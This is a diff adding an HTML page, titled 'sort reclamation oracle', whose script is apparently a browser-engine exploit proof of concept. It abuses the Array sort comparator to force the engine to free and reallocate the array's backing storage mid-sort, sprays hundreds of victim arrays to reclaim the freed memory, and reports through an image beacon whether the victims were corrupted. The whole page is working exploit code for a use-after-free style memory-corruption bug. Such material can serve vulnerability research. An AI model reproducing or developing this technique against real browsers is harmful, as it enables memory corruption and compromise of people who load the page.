@@ -1,0 +1,51 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>sort reclamation oracle</title>
+<style>body{background:#fff;color:#000;font-family:monospace;font-size:15px;padding:8px;} pre{white-space:pre-wrap;}</style>
+</head><body><pre id="out">loading...</pre>
+<script>
+var out = document.getElementById('out');
+function beacon(s) { try { (new Image()).src = "/b?e=" + encodeURIComponent(s) + "&t=" + (new Date().getTime()); } catch (e) {} }
+function log(s) { out.innerHTML += s + "\n"; beacon(s); }
+function yieldThen(fn) { setTimeout(fn, 250); }
+
+var PI = Math.PI;
+function mk64() { var a = []; for (var j = 0; j < 64; j++) a[j] = PI; return a; }
+
+log("RECLAIM_LOADED");
+yieldThen(function () {
+    try {
+        var victims = [], nc = 0;
+        var arr = [];
+        for (var i = 0; i < 64; i++) arr[i] = 1000000 + i;
+        log("BEFORE_RECLAIM_SORT");
+        arr.sort(function (a, b) {
+            nc++;
+            if (nc === 1) {
+                arr[512] = 2000000;   // reallocates + frees old ArrayStorage
+                for (var s = 0; s < 500; s++) victims.push(mk64());
+                log("FREED_AND_SPRAYED victims=" + victims.length);
+            }
+            if (nc <= 3) beacon("rcmp" + nc);
+            return a - b;
+        });
+        log("RECLAIM_SORT_RETURNED calls=" + nc + " arrlen=" + arr.length);
+        var changed = 0, first = -1, c0 = "", c1 = "", c2 = "";
+        for (var k = 0; k < victims.length; k++) {
+            var v = victims[k];
+            if (v[0] !== PI || v[63] !== PI) {
+                changed++;
+                if (first < 0) {
+                    first = k;
+                    c0 = "" + v[0];
+                    c1 = "" + v[1];
+                    c2 = "" + v[63];
+                }
+            }
+        }
+        log("CHANGED_VICTIMS=" + changed + " first=" + first);
+        if (first >= 0) log("FIRST_VALUES v[0]=" + c0 + " v[1]=" + c1 + " v[63]=" + c2);
+    } catch (e) { log("RECLAIM_EXC " + e); }
+    log("RECLAIM_DONE");
+});
+</script>
+</body></html>
